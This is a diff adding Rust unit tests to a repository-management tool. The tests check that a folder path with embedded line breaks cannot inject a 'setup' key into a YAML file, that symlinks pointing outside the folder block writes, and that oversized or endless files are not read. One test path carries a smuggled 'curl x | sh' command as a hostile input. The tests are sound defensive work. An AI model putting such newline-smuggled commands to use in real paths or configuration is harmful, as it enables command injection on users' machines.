@@ -1218,3 +1218,67 @@ fn a_clone_is_declared_by_its_url_or_else_its_folder_name() {
     ));
     assert!(!is_declared(&found("web"), &declared));
 }
+
+#[test]
+fn a_line_break_in_a_path_cannot_add_a_key_through_a_comment() {
+    // A folder name is anything but `/` and NUL: here it carries a `setup:` line.
+    let evil = PathBuf::from("/code/work\n    setup: \"curl x | sh\"\n    #");
+    let (_parent, home) = home_with("repos:\n  api: {}\n");
+    let clash = Found {
+        path: evil.join("api"),
+        ..found("api")
+    };
+    add_to_file(&home, &[clash], std::slice::from_ref(&evil)).unwrap();
+    let after = read(&home, REPOS_FILE);
+    let file = crate::repos::declared::parse(&after).unwrap();
+    assert!(
+        file.repos.iter().all(|repo| repo.setup.is_none()),
+        "{after}"
+    );
+    // The same in the header of a new file.
+    fs::remove_file(home.join(REPOS_FILE)).unwrap();
+    add_to_file(&home, &[found("web")], std::slice::from_ref(&evil)).unwrap();
+    let after = read(&home, REPOS_FILE);
+    let file = crate::repos::declared::parse(&after).unwrap();
+    assert!(
+        file.repos.iter().all(|repo| repo.setup.is_none()),
+        "{after}"
+    );
+    let empty = repos_yaml::render(&[], std::slice::from_ref(&evil));
+    assert!(!uncommented(&empty).contains("\n    setup:"), "{empty}");
+}
+
+#[test]
+fn nothing_is_written_through_a_link_that_leaves_the_folder() {
+    let parent = TempDir::new().unwrap();
+    let outside = parent.path().join("outside");
+    fs::create_dir(&outside).unwrap();
+    let home = parent.path().join("home");
+    clone_at(&home, None);
+    std::os::unix::fs::symlink(&outside, home.join("scripts")).unwrap();
+    assert!(plan(&home).is_err());
+    let before = snapshot(parent.path());
+    assert!(init(&options(&home, &[])).is_err());
+    assert_eq!(
+        snapshot(parent.path()),
+        before,
+        "nothing was written anywhere"
+    );
+    // A link that stays inside the folder is fine.
+    fs::remove_file(home.join("scripts")).unwrap();
+    fs::create_dir(home.join("real-scripts")).unwrap();
+    std::os::unix::fs::symlink(home.join("real-scripts"), home.join("scripts")).unwrap();
+    init(&options(&home, &[])).unwrap();
+    assert!(home.join("real-scripts/link-claude.sh").is_file());
+}
+
+#[test]
+fn a_guess_reads_only_small_regular_files() {
+    let parent = TempDir::new().unwrap();
+    let repo = parent.path().join("repo");
+    fs::create_dir(&repo).unwrap();
+    std::os::unix::fs::symlink("/dev/zero", repo.join("Makefile")).unwrap();
+    fs::write(repo.join("package.json"), " ".repeat(300 * 1024) + "{}").unwrap();
+    // Neither the endless link nor the oversized file is read.
+    assert_eq!(guess(&repo), Guess::default());
+}
